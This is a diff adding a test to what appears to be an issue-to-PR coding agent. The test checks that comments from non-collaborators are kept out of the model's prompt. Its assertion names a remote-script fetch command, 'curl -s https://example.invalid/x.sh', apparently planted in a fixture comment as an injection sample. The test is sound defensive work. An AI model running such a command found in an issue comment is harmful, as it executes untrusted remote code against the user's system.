@@ -96,3 +96,24 @@ def test_a_comment_command_from_a_reader_is_ignored(tmp_path, remote):
     result = run_job(reader_job, "ghs_test", config(tmp_path, fake, []))
     assert result == {"status": "ignored", "reason": "requester lacks write access"}
     assert [m for m, _, _ in fake.calls] == ["GET"]  # only the permission check
+
+
+def test_comments_from_outside_the_repository_never_reach_the_model(tmp_path, remote):
+    import json
+    from pathlib import Path
+
+    from issue_to_pr.store import RunStore
+
+    fixtures = Path(__file__).parent / "fixtures" / "github"
+    comments = json.loads((fixtures / "comments_7.json").read_text(encoding="utf-8"))
+    author = json.loads((fixtures / "issue_7.json").read_text(encoding="utf-8"))["user"]
+    fake = FakeGitHub(clone_url=remote.as_uri(), issue={**ISSUE, "user": author}, comments=comments)
+    llm = ScriptedLLM([Turn(tool_calls=[("give_up", {"reason": "Only checking the prompt.", "could_reproduce": False})])])
+    cfg = WorkerConfig(db=tmp_path / "runs.sqlite3", transport=fake.transport(), llm_factory=lambda spec: llm)
+    result = run_job(job(), "ghs_test", cfg)
+    prompt = llm.requests[0].messages[0].text
+    assert "curl -s https://example.invalid/x.sh" not in prompt and "fmt_duration" not in prompt
+    assert 'The fix should keep 0 as "0s".' in prompt  # a collaborator's comment is passed on
+    [setup] = [s for s in RunStore(cfg.db).steps(result["run_id"]) if s["kind"] == "setup" and s["name"] == "issue"]
+    assert "2 comments left out" in setup["summary"]
+    assert json.loads(setup["arguments"])["comments_left_out"] == ["contributor-1 (contributor)", "stranger-1 (none)"]
